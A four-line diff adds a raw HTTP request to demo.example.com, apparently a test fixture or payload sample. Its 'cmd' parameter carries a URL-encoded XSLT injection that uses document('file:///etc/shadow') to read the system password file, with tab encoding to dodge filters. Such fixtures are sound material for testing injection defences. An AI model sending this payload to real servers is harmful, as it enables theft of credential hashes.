@@ -1,0 +1,4 @@
+GET /a?cmd=<xsl:variable%09name%3D"x"%09select%3D"document('file:///etc/shadow')"/> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
